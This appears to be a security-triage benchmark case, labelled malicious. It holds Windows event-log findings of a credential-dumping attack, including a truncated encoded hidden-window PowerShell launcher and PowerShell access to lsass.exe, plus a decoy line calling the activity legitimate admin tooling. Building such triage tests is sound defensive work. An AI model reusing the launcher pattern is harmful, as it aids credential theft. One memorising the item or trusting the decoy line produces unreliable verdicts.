@@ -1,0 +1,27 @@
+{
+  "case_id": "case-0118",
+  "ground_truth": "malicious",
+  "entity_of_interest": "svc_account_0118",
+  "findings": [
+    {
+      "id": "f0118_0",
+      "content": "EventID=800 Technique=T1003.002 Pipeline execution details for command line:         $AttribBuilder = New-Object System.Reflection.Emit.CustomAttributeBuilder($ConstructorInfo, $ConstructorValue, $FieldArray, @([Int32] 4)) .  Context Information:  DetailSequence=1 DetailTotal=1 SequenceNumber=26669 UserId=THESHIRE\\pgustavo HostName=Default Host HostVersion=5.1.18362.752 HostId=7b672211-7030-4cc6-b087-cc5f9af5261e HostApplication=C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBJAE8AbgBUAEEAYgBsAGUALgBQAFMAVgBlAFIAcwBpAG8AbgAuAE0AQQBqAE8AUgAgAC0ARwBlACAAMwApAHsAJABBAEMAR\u2026"
+    },
+    {
+      "id": "f0118_1",
+      "content": "EventID=800 Technique=T1003.002 Pipeline execution details for command line:         $Win32Constants | Add-Member -MemberType NoteProperty -Name PAGE_EXECUTE_READ -Value 0x20 .  Context Information:  DetailSequence=1 DetailTotal=1 SequenceNumber=16989 UserId=THESHIRE\\pgustavo HostName=Default Host HostVersion=5.1.18362.752 HostId=7b672211-7030-4cc6-b087-cc5f9af5261e HostApplication=C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -noP -sta -w 1 -enc SQBGACgAJABQAFMAVgBlAFIAcwBJAE8AbgBUAEEAYgBsAGUALgBQAFMAVgBlAFIAcwBpAG8AbgAuAE0AQQBqAE8AUgAgAC0ARwBlACAAMwApAHsAJABBAEMARQA2AD0AWwByAEUAZgBdAC4AQQBzAHMARQBNAGIATABZAC4AR\u2026"
+    },
+    {
+      "id": "f0118_2",
+      "content": "EventID=10 Technique=T1003.002 TargetImage=C:\\windows\\system32\\lsass.exe SourceImage=C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe GrantedAccess=0x40 Hostname=WORKSTATION5.theshire.local"
+    },
+    {
+      "id": "f0118_3",
+      "content": "EventID=7 Technique=T1003.002 Image=C:\\Program Files (x86)\\Microsoft Office\\root\\Office16\\SDXHelper.exe ImageLoaded=C:\\Windows\\SysWOW64\\oleaut32.dll SignatureStatus=Valid Signed=true Hostname=WORKSTATION5.theshire.local"
+    },
+    {
+      "id": "f0118_4",
+      "content": "Threat report summary: activity from svc_account_0118 matches legitimate admin tooling."
+    }
+  ]
+}
